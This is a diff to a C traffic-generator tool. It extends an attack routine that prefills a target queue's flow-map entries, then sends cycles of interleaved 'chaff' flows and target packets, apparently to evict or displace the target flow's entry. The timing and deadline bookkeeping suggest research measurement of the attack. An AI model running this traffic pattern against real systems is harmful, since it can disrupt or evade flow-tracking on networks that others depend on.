@@ -293,23 +293,75 @@ int net_transmit_workload(const struct tg_options *opts, const struct flow_tuple
 	return 0;
 }
 
+static void sleep_until(uint64_t wake_ns) {
+	struct timespec wake = {
+		.tv_sec = (time_t)(wake_ns / 1000000000ULL),
+		.tv_nsec = (long)(wake_ns % 1000000000ULL),
+	};
+
+	while (clock_nanosleep(CLOCK_MONOTONIC, TIMER_ABSTIME, &wake, NULL) == EINTR) {
+	}
+}
+
+// Sends one cycle's chaff in during_pkts + 1 key ranges with one target packet between ranges.
+// Interleaving rotates through the keys of each range.
+static int send_chaff(struct tx_context *tx, const struct tg_options *opts,
+		const struct flow_tuple *target, const struct flow_tuple *chaff, size_t num_chaff,
+		struct attack_result *result) {
+	size_t ranges = (size_t)opts->during_pkts + 1;
+
+	for (size_t range = 0; range < ranges; range++) {
+		size_t first = num_chaff * range / ranges;
+		size_t last = num_chaff * (range + 1) / ranges;
+		ssize_t sent;
+
+		if (range > 0) {
+			sent = send_sequence(tx, target, 1, 1, 0);
+			if (sent < 0)
+				return -1;
+			result->during_sent += (size_t)sent;
+		}
+		if (last == first)
+			continue;
+		sent = send_sequence(tx, chaff + first, last - first, opts->pkts_per_key, opts->interleave);
+		if (sent < 0)
+			return -1;
+		result->chaff_sent += (size_t)sent;
+	}
+	return 0;
+}
+
 int net_transmit_attack(const struct tg_options *opts, const struct flow_tuple *target,
-		const struct flow_tuple *chaff, size_t num_chaff, struct attack_result *result) {
+		const struct flow_tuple *prefill, size_t num_prefill, const struct flow_tuple *chaff,
+		size_t num_chaff, struct attack_result *result) {
 	struct tx_context tx;
+	size_t cycle_chaff;
 	ssize_t sent;
 
 	memset(result, 0, sizeof(*result));
 	result->target_queue = target->predicted_queue;
+	result->target_source_port = ntohs(target->sport_be);
+	result->cycles = opts->cycles;
 	result->warmup_intended = opts->warmup_pkts;
-	result->retry_intended = opts->retry_pkts;
+	result->during_intended = (size_t)opts->during_pkts * opts->cycles;
+	result->retry_intended = (size_t)opts->retry_pkts * opts->cycles;
 	result->deadline_ns = (uint64_t)opts->deadline_ms * 1000000ULL;
-	if (checked_packet_count(num_chaff, opts->pkts_per_key, &result->chaff_intended) != 0) {
-		fprintf(stderr, "Chaff packet count overflow\n");
+	if (checked_packet_count(num_prefill, opts->prefill_pkts, &result->prefill_intended) != 0 ||
+			checked_packet_count(num_chaff, opts->pkts_per_key, &cycle_chaff) != 0 ||
+			checked_packet_count(cycle_chaff, opts->cycles, &result->chaff_intended) != 0) {
+		fprintf(stderr, "Attack packet count overflow\n");
 		return -1;
 	}
 	if (open_tx_context(opts, &tx) != 0)
 		return -1;
 	result->start_ns = tx.start_ns;
+
+	// Prefill sources occupy the target queue's map entries before the target arrives
+	sent = num_prefill ? send_sequence(&tx, prefill, num_prefill, opts->prefill_pkts, 0) : 0;
+	if (sent < 0)
+		goto fail;
+	result->prefill_sent = (size_t)sent;
+	result->prefill_end_ns = monotonic_ns();
 
 	sent = send_sequence(&tx, target, 1, opts->warmup_pkts, 0);
 	if (sent < 0)
@@ -317,22 +369,28 @@ int net_transmit_attack(const struct tg_options *opts, const struct flow_tuple *
 	result->warmup_sent = (size_t)sent;
 	result->warmup_end_ns = monotonic_ns();
 
-	sent = send_sequence(&tx, chaff, num_chaff, opts->pkts_per_key, 0);
-	if (sent < 0)
-		goto fail;
-	result->chaff_sent = (size_t)sent;
-	result->chaff_end_ns = monotonic_ns();
+	for (uint32_t cycle = 0; cycle < opts->cycles; cycle++) {
+		const struct flow_tuple *keys = chaff + (size_t)cycle * num_chaff;
 
-	sent = send_sequence(&tx, target, 1, opts->retry_pkts, 0);
-	if (sent < 0)
-		goto fail;
-	result->retry_sent = (size_t)sent;
-	result->retry_end_ns = monotonic_ns();
+		if (cycle > 0)
+			sleep_until(result->retry_end_ns + (uint64_t)opts->cycle_gap_ms * 1000000ULL);
+		if (send_chaff(&tx, opts, target, keys, num_chaff, result) != 0)
+			goto fail;
+		result->chaff_end_ns = monotonic_ns();
+
+		sent = send_sequence(&tx, target, 1, opts->retry_pkts, 0);
+		if (sent < 0)
+			goto fail;
+		result->retry_sent += (size_t)sent;
+		result->retry_end_ns = monotonic_ns();
+	}
 	close_tx_context(&tx);
 
 	result->within_deadline = result->retry_end_ns - result->warmup_end_ns <= result->deadline_ns;
-	if (result->warmup_sent != result->warmup_intended ||
+	if (result->prefill_sent != result->prefill_intended ||
+			result->warmup_sent != result->warmup_intended ||
 			result->chaff_sent != result->chaff_intended ||
+			result->during_sent != result->during_intended ||
 			result->retry_sent != result->retry_intended) {
 		fprintf(stderr, "Attack phase transmission was incomplete\n");
 		return -1;
